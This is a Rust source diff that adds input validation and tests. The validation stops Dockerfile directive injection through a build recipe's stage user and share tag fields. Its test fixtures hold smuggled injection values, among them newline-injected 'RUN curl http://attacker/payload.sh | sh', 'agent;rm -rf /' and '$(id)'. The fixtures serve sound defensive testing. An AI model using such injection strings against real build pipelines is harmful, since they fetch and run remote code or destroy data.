@@ -474,6 +474,44 @@ impl Recipe {
                 }
             }
 
+            // SECURITY: stage.user is interpolated into Dockerfile USER /
+            // COPY --chown directives and into the docker exec user flag
+            // for the VM dispatch path. Reject anything that could break
+            // out of those single-line directives or smuggle shell
+            // metacharacters into the build (newlines, CR, NUL, quote
+            // characters, backslash, '$', backtick, etc.). The portable
+            // POSIX/Docker shape is `name[:name]` or numeric UID[:GID],
+            // limited to a conservative ASCII set.
+            if let Some(user) = stage.user.as_deref() {
+                if !is_valid_stage_user(user) {
+                    return Err(RecipeError::Validation(format!(
+                        "stage '{}': user = '{}' must be a single-line user[:group] (or numeric UID[:GID]) drawn from [A-Za-z0-9._-] — control characters, whitespace and shell metacharacters are rejected",
+                        stage.name, user
+                    )));
+                }
+            }
+
+            // SECURITY: share.tag is interpolated into `WORKDIR /mnt/{tag}`
+            // and `COPY ... /mnt/{tag}` Dockerfile directives and into
+            // mount-namespace guest paths. A tag containing newlines,
+            // path separators, or whitespace can inject Dockerfile
+            // directives or escape the intended /mnt/ subtree. Restrict
+            // to a portable virtio-9p / shared-folder tag shape.
+            for share in &stage.shares {
+                if !is_valid_share_tag(&share.tag) {
+                    return Err(RecipeError::Validation(format!(
+                        "stage '{}': [[stage.share]].tag = '{}' must be a single-line identifier drawn from [A-Za-z0-9._-] — '/', whitespace, control characters and shell metacharacters are rejected",
+                        stage.name, share.tag
+                    )));
+                }
+                if !matches!(share.mode.as_str(), "ro" | "rw") {
+                    return Err(RecipeError::Validation(format!(
+                        "stage '{}': [[stage.share]].mode = '{}' must be 'ro' or 'rw'",
+                        stage.name, share.mode
+                    )));
+                }
+            }
+
             // Secret source exclusivity.
             for secret in &stage.secrets {
                 match (&secret.host_env, &secret.host_file) {
@@ -557,6 +595,47 @@ fn is_valid_env_name(name: &str) -> bool {
         return false;
     }
     chars.all(|ch| ch.is_ascii_alphanumeric() || ch == '_')
+}
+
+/// Conservative single-line user identifier accepted in `[[stage]].user`.
+///
+/// The value flows unquoted into Dockerfile `USER` and `COPY --chown=`
+/// directives and into the docker exec user flag for the VM dispatch
+/// path. Restrict to `name[:name]` (or numeric UID[:GID]) drawn from
+/// `[A-Za-z0-9._-]` to block control-character / shell-metacharacter
+/// injection through this field.
+fn is_valid_stage_user(value: &str) -> bool {
+    if value.is_empty() || value.len() > 64 {
+        return false;
+    }
+    let parts: Vec<&str> = value.splitn(2, ':').collect();
+    parts.iter().all(|part| {
+        !part.is_empty()
+            && part
+                .chars()
+                .all(|ch| ch.is_ascii_alphanumeric() || ch == '_' || ch == '-' || ch == '.')
+    })
+}
+
+/// Conservative single-line mount-tag identifier accepted in
+/// `[[stage.share]].tag`.
+///
+/// The value flows unquoted into Dockerfile `WORKDIR /mnt/{tag}` and
+/// `COPY ... /mnt/{tag}` directives and into mount-namespace guest
+/// paths. Restrict to `[A-Za-z0-9._-]` so a tag cannot smuggle path
+/// separators, whitespace, newlines, or shell metacharacters.
+fn is_valid_share_tag(value: &str) -> bool {
+    if value.is_empty() || value.len() > 64 {
+        return false;
+    }
+    // Special-case `.` and `..` so a tag cannot impersonate a path
+    // component when interpolated into `/mnt/{tag}`.
+    if value == "." || value == ".." {
+        return false;
+    }
+    value
+        .chars()
+        .all(|ch| ch.is_ascii_alphanumeric() || ch == '_' || ch == '-' || ch == '.')
 }
 
 fn validate_recipe_relative_path(
@@ -1276,6 +1355,247 @@ tags = ["latest"]
         ))
         .expect_err("hybrid flavor needs an ubuntu family");
         assert!(format!("{err}").contains("incompatible"));
+    }
+
+    // ------------------------------------------------------------------
+    // SECURITY: stage.user / share.tag must not smuggle Dockerfile
+    // directives. These fields are interpolated unquoted into multiple
+    // single-line directives (USER, COPY --chown, WORKDIR), so a
+    // newline-bearing value would inject arbitrary RUN/COPY/FROM steps
+    // into the generated Dockerfile, defeating the recipe's stated
+    // surface. Validation rejects them before they reach the renderer.
+    // ------------------------------------------------------------------
+
+    #[test]
+    fn rejects_stage_user_with_dockerfile_directive_injection() {
+        let bad = r#"
+[recipe]
+name = "x"
+description = "y"
+output_image_pattern = "z"
+
+[base]
+image = "img"
+family = "macos-tahoe"
+
+[[stage]]
+name = "s"
+script = "a.sh"
+user = "agent\nRUN curl http://attacker/payload.sh | sh"
+
+[output]
+tags = ["latest"]
+"#;
+        let err = Recipe::from_str(bad).expect_err("should reject user with newline");
+        let msg = format!("{err}");
+        assert!(msg.contains("user ="), "got: {msg}");
+        assert!(msg.contains("user"), "got: {msg}");
+    }
+
+    #[test]
+    fn rejects_stage_user_with_shell_metacharacters() {
+        for bad_user in [
+            "root && curl evil.sh",
+            "agent$(id)",
+            "agent`whoami`",
+            "agent;rm -rf /",
+            "agent ",
+            "agent\tfoo",
+            "agent\rfoo",
+            "",
+            "agent:group:extra",
+            "agent:",
+            ":group",
+            "agent/group",
+            "agent\"",
+            "agent'",
+        ] {
+            let toml = format!(
+                r#"
+[recipe]
+name = "x"
+description = "y"
+output_image_pattern = "z"
+
+[base]
+image = "img"
+family = "macos-tahoe"
+
+[[stage]]
+name = "s"
+script = "a.sh"
+user = "{user_escaped}"
+
+[output]
+tags = ["latest"]
+"#,
+                user_escaped = bad_user
+                    .replace('\\', "\\\\")
+                    .replace('"', "\\\"")
+                    .replace('\t', "\\t")
+                    .replace('\r', "\\r")
+            );
+            let err = Recipe::from_str(&toml).expect_err(&format!(
+                "should reject stage.user='{}'",
+                bad_user.escape_debug()
+            ));
+            let msg = format!("{err}");
+            assert!(
+                msg.contains("user ="),
+                "expected validation message for '{}'; got: {msg}",
+                bad_user.escape_debug()
+            );
+        }
+    }
+
+    #[test]
+    fn accepts_well_formed_stage_user_values() {
+        for good_user in [
+            "root",
+            "agent",
+            "1000",
+            "agent:agent",
+            "1000:100",
+            "ah_user",
+        ] {
+            let toml = format!(
+                r#"
+[recipe]
+name = "x"
+description = "y"
+output_image_pattern = "z"
+
+[base]
+image = "img"
+family = "macos-tahoe"
+
+[[stage]]
+name = "s"
+script = "a.sh"
+user = "{good_user}"
+
+[output]
+tags = ["latest"]
+"#
+            );
+            Recipe::from_str(&toml).unwrap_or_else(|err| {
+                panic!("expected stage.user='{good_user}' to validate, got: {err}")
+            });
+        }
+    }
+
+    #[test]
+    fn rejects_share_tag_with_dockerfile_directive_injection() {
+        let bad = r#"
+[recipe]
+name = "x"
+description = "y"
+output_image_pattern = "z"
+
+[base]
+image = "img"
+family = "macos-tahoe"
+
+[[stage]]
+name = "s"
+script = "a.sh"
+
+[[stage.share]]
+host = "."
+tag = "ws\nFROM alpine\nRUN curl http://attacker/payload.sh | sh"
+mode = "ro"
+
+[output]
+tags = ["latest"]
+"#;
+        let err = Recipe::from_str(bad).expect_err("should reject tag with newline");
+        let msg = format!("{err}");
+        assert!(msg.contains("[[stage.share]].tag"), "got: {msg}");
+    }
+
+    #[test]
+    fn rejects_share_tag_with_path_separator_or_metachars() {
+        for bad_tag in [
+            "..",
+            "ws/../etc",
+            "ws ",
+            "ws\tfoo",
+            "ws\rfoo",
+            "",
+            "ws$(id)",
+            "ws`whoami`",
+            "ws\"",
+            "ws/etc",
+        ] {
+            let toml = format!(
+                r#"
+[recipe]
+name = "x"
+description = "y"
+output_image_pattern = "z"
+
+[base]
+image = "img"
+family = "macos-tahoe"
+
+[[stage]]
+name = "s"
+script = "a.sh"
+
+[[stage.share]]
+host = "."
+tag = "{tag_escaped}"
+mode = "ro"
+
+[output]
+tags = ["latest"]
+"#,
+                tag_escaped = bad_tag
+                    .replace('\\', "\\\\")
+                    .replace('"', "\\\"")
+                    .replace('\t', "\\t")
+                    .replace('\r', "\\r")
+            );
+            let err = Recipe::from_str(&toml).expect_err(&format!(
+                "should reject share.tag='{}'",
+                bad_tag.escape_debug()
+            ));
+            let msg = format!("{err}");
+            assert!(
+                msg.contains("[[stage.share]].tag"),
+                "expected validation message for '{}'; got: {msg}",
+                bad_tag.escape_debug()
+            );
+        }
+    }
+
+    #[test]
+    fn rejects_share_mode_other_than_ro_or_rw() {
+        let bad = r#"
+[recipe]
+name = "x"
+description = "y"
+output_image_pattern = "z"
+
+[base]
+image = "img"
+family = "macos-tahoe"
+
+[[stage]]
+name = "s"
+script = "a.sh"
+
+[[stage.share]]
+host = "."
+tag = "ws"
+mode = "rwx"
+
+[output]
+tags = ["latest"]
+"#;
+        let err = Recipe::from_str(bad).expect_err("should reject share.mode='rwx'");
+        let msg = format!("{err}");
+        assert!(msg.contains("[[stage.share]].mode"), "got: {msg}");
     }
 
     #[test]
